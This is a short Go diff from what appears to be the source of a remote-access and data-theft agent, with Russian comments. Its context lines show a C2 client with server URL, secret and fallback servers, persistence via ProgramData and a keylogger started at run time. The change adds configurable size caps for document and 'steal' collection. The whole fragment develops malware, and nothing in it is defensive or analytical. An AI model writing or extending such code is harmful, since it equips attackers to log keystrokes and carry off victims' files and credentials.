@@ -41,6 +41,9 @@ type Config struct {
 	Secret    string   `json:"secret"`
 	Servers   []string `json:"servers,omitempty"` // запасные веб-сиды (если основной сервер лёг)
 	Install   bool     `json:"install,omitempty"` // пропустить перенос в ProgramData/персистентность
+	// Лимиты сборов, МиБ (0 — значения по умолчанию).
+	DocsMaxMB  int `json:"docs_max_mb,omitempty"`
+	StealMaxMB int `json:"steal_max_mb,omitempty"`
 }
 
 type Agent struct {
@@ -140,6 +143,12 @@ func Run() error {
 	}
 	_ = keylog.start()
 	defer keylog.stop()
+	if cf.DocsMaxMB > 0 {
+		docMaxAll = int64(cf.DocsMaxMB) << 20
+	}
+	if cf.StealMaxMB > 0 {
+		stealMax = int64(cf.StealMaxMB) << 20
+	}
 	a := &Agent{cf: cf, client: c2.New(cf.ServerURL, cf.Secret), hostname: sysinfo.Hostname(), username: sysinfo.Username(), wake: make(chan *c2.Task, 1)}
 	modmgr.init(cf)
 
